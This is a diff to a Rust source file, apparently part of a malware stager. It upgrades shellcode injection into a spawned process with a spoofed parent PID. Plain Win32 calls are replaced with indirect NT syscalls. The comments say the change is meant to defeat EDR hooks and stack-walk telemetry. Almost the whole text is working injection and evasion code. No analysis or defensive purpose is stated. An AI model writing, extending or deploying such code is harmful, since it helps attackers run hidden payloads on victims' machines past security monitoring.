@@ -1,10 +1,15 @@
 // injection.rs
 // Spawns a sacrificial process with a spoofed parent PID, then injects
-// shellcode via VirtualAllocEx → WriteProcessMemory → VirtualProtect(RX)
-// → CreateRemoteThread.
+// shellcode via indirect NT syscalls:
 //
-// No OEP patching, no SetThreadContext, no thread suspension.
-// This is the simplest remote-thread injection paired with PPID spoofing.
+//   NtAllocateVirtualMemory  (RW)
+//   NtWriteVirtualMemory
+//   NtProtectVirtualMemory   (RX)
+//   NtCreateThreadEx
+//
+// Execution jumps to the `syscall` instruction inside ntdll, so the kernel
+// return address points into ntdll rather than our allocation, defeating
+// EDR stack-walk telemetry. See syscall.rs for stub details.
 
 use std::ffi::c_void;
 use std::ptr::null_mut;
@@ -15,6 +20,13 @@ use windows::Win32::System::Threading::{
 };
 
 use crate::dynload;
+use crate::syscall::{
+    init_syscalls,
+    nt_alloc_virtual_memory,
+    nt_write_virtual_memory,
+    nt_protect_virtual_memory,
+    nt_create_thread_ex,
+};
 use crate::utils::to_wide_null;
 
 const PARENT_PROCESS_ATTR: usize = 0x00020000;
@@ -22,16 +34,20 @@ const PROCESS_ALL_ACCESS:  u32   = 0x001FFFFF;
 const PAGE_READWRITE:      u32   = 0x04;
 const PAGE_EXECUTE_READ:   u32   = 0x20;
 const MEM_COMMIT_RESERVE:  u32   = 0x3000;
+const THREAD_ALL_ACCESS:   u32   = 0x001FFFFF;
 
 pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
     unsafe {
-        // ── Resolve APIs ──────────────────────────────────────────────────────
+        // Resolve SSNs and syscall addresses once before injection.
+        if !init_syscalls() {
+            return Err("syscall init failed".into());
+        }
+
+        // ── Resolve process management APIs ───────────────────────────────────
+        // These stay as kernel32 calls — the sensitive memory/thread ops below
+        // are what EDRs hook most aggressively.
         let fn_open_process   = dynload::open_process()           .ok_or("OpenProcess")?;
         let fn_close_handle   = dynload::close_handle()           .ok_or("CloseHandle")?;
-        let fn_valloc_ex      = dynload::virtual_alloc_ex()       .ok_or("VirtualAllocEx")?;
-        let fn_vprotect_ex    = dynload::virtual_protect_ex()     .ok_or("VirtualProtectEx")?;
-        let fn_write_mem      = dynload::write_process_memory()   .ok_or("WriteProcessMemory")?;
-        let fn_crt            = dynload::create_remote_thread()   .ok_or("CreateRemoteThread")?;
         let fn_init_attr      = dynload::init_proc_thread_attr()  .ok_or("InitializeProcThreadAttributeList")?;
         let fn_update_attr    = dynload::update_proc_thread_attr().ok_or("UpdateProcThreadAttribute")?;
         let fn_delete_attr    = dynload::delete_proc_thread_attr().ok_or("DeleteProcThreadAttributeList")?;
@@ -73,7 +89,7 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
         si_ex.lpAttributeList = LPPROC_THREAD_ATTRIBUTE_LIST(attr_list as *mut _);
 
         let mut pi: PROCESS_INFORMATION = std::mem::zeroed();
-        let target_str = unsafe { crate::config::STAGER_CONFIG.inject_target() }.to_owned();
+        let target_str = crate::config::STAGER_CONFIG.inject_target().to_owned();
         let mut target_path = to_wide_null(&target_str);
 
         if fn_create_process(
@@ -89,50 +105,63 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
             return Err("CreateProcessW failed".into());
         }
 
-        // Allow the target process to finish loading its DLL chain before injecting.
         fn_sleep(500);
 
-        // ── Allocate RW, write shellcode, harden to RX — never RWX ───────────
-        let mem = fn_valloc_ex(
-            pi.hProcess.0 as *mut c_void, null_mut(),
-            shellcode.len(), MEM_COMMIT_RESERVE, PAGE_READWRITE,
+        let proc = pi.hProcess.0 as *mut c_void;
+
+        // ── NtAllocateVirtualMemory RW ────────────────────────────────────────
+        let mut base: *mut c_void = null_mut();
+        let mut region_size: usize = shellcode.len();
+        let status = nt_alloc_virtual_memory(
+            proc, &mut base, 0, &mut region_size,
+            MEM_COMMIT_RESERVE, PAGE_READWRITE,
         );
-        if mem.is_null() {
+        if status < 0 || base.is_null() {
             fn_delete_attr(attr_list);
             let _ = fn_close_handle(parent_handle);
-            let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+            let _ = fn_close_handle(proc);
             let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
-            return Err("VirtualAllocEx failed".into());
+            return Err(format!("NtAllocateVirtualMemory failed: {:#x}", status as u32));
         }
 
-        if fn_write_mem(
-            pi.hProcess.0 as *mut c_void, mem,
-            shellcode.as_ptr() as *const c_void, shellcode.len(), null_mut(),
-        ) == 0 {
+        // ── NtWriteVirtualMemory ──────────────────────────────────────────────
+        let status = nt_write_virtual_memory(
+            proc, base,
+            shellcode.as_ptr() as *const c_void,
+            shellcode.len(), null_mut(),
+        );
+        if status < 0 {
             fn_delete_attr(attr_list);
             let _ = fn_close_handle(parent_handle);
-            let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+            let _ = fn_close_handle(proc);
             let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
-            return Err("WriteProcessMemory failed".into());
+            return Err(format!("NtWriteVirtualMemory failed: {:#x}", status as u32));
         }
 
-        let mut old: u32 = 0;
-        fn_vprotect_ex(pi.hProcess.0 as *mut c_void, mem, shellcode.len(), PAGE_EXECUTE_READ, &mut old);
-
-        // ── CreateRemoteThread → shellcode ────────────────────────────────────
-        let h_thread = fn_crt(
-            pi.hProcess.0 as *mut c_void, null_mut(), 0,
-            Some(std::mem::transmute(mem)),
-            null_mut(), 0, null_mut(),
+        // ── NtProtectVirtualMemory RW → RX ────────────────────────────────────
+        let mut protect_base = base;
+        let mut protect_size = shellcode.len();
+        let mut old_protect: u32 = 0;
+        nt_protect_virtual_memory(
+            proc, &mut protect_base, &mut protect_size,
+            PAGE_EXECUTE_READ, &mut old_protect,
         );
-        if !h_thread.is_null() {
+
+        // ── NtCreateThreadEx → shellcode ──────────────────────────────────────
+        let mut h_thread: *mut c_void = null_mut();
+        let status = nt_create_thread_ex(
+            &mut h_thread, THREAD_ALL_ACCESS, null_mut(),
+            proc, base as *const c_void, null_mut(),
+            0, 0, 0, 0, null_mut(),
+        );
+        if status >= 0 && !h_thread.is_null() {
             let _ = fn_close_handle(h_thread);
         }
 
         // ── Clean up ──────────────────────────────────────────────────────────
         fn_delete_attr(attr_list);
         let _ = fn_close_handle(parent_handle);
-        let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+        let _ = fn_close_handle(proc);
         let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
 
         Ok(())
